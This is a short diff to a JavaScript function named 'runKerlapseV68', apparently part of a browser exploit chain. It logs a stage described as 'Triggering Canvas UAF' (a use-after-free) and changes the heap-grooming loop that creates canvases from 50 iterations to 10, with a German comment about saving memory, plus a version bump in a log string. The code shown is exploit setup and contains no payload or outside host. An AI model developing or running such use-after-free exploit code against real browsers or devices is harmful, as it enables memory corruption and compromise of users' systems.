@@ -1,9 +1,10 @@
 window.runKerlapseV68 = async function() {
-    KerUtils.log("Main", "=== STARTING KERLAPSE V83 ===", "info");
+    KerUtils.log("Main", "=== STARTING KERLAPSE V84 ===", "info");
 
     try {
         KerUtils.log("Stage 1", "Triggering Canvas UAF...", "info");
-        for(let i=0; i<50; i++) { let c = document.createElement('canvas'); c.getContext('2d'); }
+        // Reduziert auf 10 Canvases, um Speicher zu sparen
+        for(let i=0; i<10; i++) { let c = document.createElement('canvas'); c.getContext('2d'); }
         
         const canvas = document.createElement('canvas');
         canvas.width = 768; canvas.height = 768;
